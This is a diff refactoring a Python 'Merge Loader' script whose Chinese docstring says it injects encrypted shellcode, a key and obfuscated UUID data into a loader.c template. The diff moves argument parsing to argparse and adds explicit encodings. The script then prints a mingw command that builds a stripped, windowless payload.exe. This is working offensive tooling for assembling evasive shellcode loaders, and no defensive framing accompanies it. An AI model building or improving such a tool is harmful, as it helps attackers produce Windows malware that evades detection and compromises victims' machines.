@@ -3,59 +3,55 @@
 Merge Loader — 将加密 shellcode + 密钥 + 混淆数据注入 loader.c 模板，
 生成可直接编译的 C 文件。
 """
-import sys
+from __future__ import annotations
+
+import argparse
 import os
+import sys
 
-TEMPLATE = os.path.join(os.path.dirname(__file__), 'loader.c')
+TEMPLATE = os.path.join(os.path.dirname(__file__), "loader.c")
 
 
-def main():
-    if len(sys.argv) < 2:
-        print(f"Usage: python {sys.argv[0]} <encrypted.c> <key.c> [obfuscated.c] [-o output.c]")
-        sys.exit(1)
+def parse_args(argv: list[str] | None = None) -> argparse.Namespace:
+    parser = argparse.ArgumentParser(
+        description="Merge encrypted shellcode, key, and optional obfuscated data into loader.c"
+    )
+    parser.add_argument("encrypted_file", help="Encrypted shellcode C snippet")
+    parser.add_argument("key_file", nargs="?", default=None, help="Optional decryption key C snippet")
+    parser.add_argument("obfuscated_file", nargs="?", default=None, help="Optional obfuscated payload C snippet")
+    parser.add_argument("-o", "--output", dest="out_file", default="loader_final.c", help="Output C file path")
+    return parser.parse_args(argv)
 
-    encrypted_file = sys.argv[1]
-    key_file = sys.argv[2] if len(sys.argv) > 2 else None
-    obfuscated_file = None
-    out_file = 'loader_final.c'
 
-    args = sys.argv[3:]
-    i = 0
-    while i < len(args):
-        if args[i] == '-o' and i + 1 < len(args):
-            out_file = args[i + 1]
-            i += 2
-        elif args[i].endswith('.c') and 'obfuscated' in args[i]:
-            obfuscated_file = args[i]
-            i += 1
-        else:
-            i += 1
+def main(argv: list[str] | None = None) -> int:
+    args = parse_args(argv)
 
-    with open(TEMPLATE) as f:
+    with open(TEMPLATE, encoding="utf-8") as f:
         template = f.read()
 
     # 注入 shellcode
-    with open(encrypted_file) as f:
+    with open(args.encrypted_file, encoding="utf-8") as f:
         sc = f.read()
-    template = template.replace('// SHELLCODE_PLACEHOLDER', sc)
+    template = template.replace("// SHELLCODE_PLACEHOLDER", sc)
 
     # 注入密钥
-    if key_file:
-        with open(key_file) as f:
+    if args.key_file:
+        with open(args.key_file, encoding="utf-8") as f:
             key = f.read()
-        template = template.replace('// KEY_PLACEHOLDER', key)
+        template = template.replace("// KEY_PLACEHOLDER", key)
 
     # 注入混淆数据
-    if obfuscated_file:
-        with open(obfuscated_file) as f:
+    if args.obfuscated_file:
+        with open(args.obfuscated_file, encoding="utf-8") as f:
             obf = f.read()
-        template = template.replace('// UUID_PLACEHOLDER', obf)
+        template = template.replace("// UUID_PLACEHOLDER", obf)
 
-    with open(out_file, 'w') as f:
+    with open(args.out_file, "w", encoding="utf-8", newline="\n") as f:
         f.write(template)
-    print(f"[+] {out_file}")
-    print(f"    编译: x86_64-w64-mingw32-gcc -o payload.exe {out_file} -mwindows -Os -static -s -lrpcrt4")
+    print(f"[+] {args.out_file}")
+    print(f"    编译: x86_64-w64-mingw32-gcc -o payload.exe {args.out_file} -mwindows -Os -static -s -lrpcrt4")
+    return 0
 
 
-if __name__ == '__main__':
-    main()
+if __name__ == "__main__":
+    raise SystemExit(main(sys.argv[1:]))
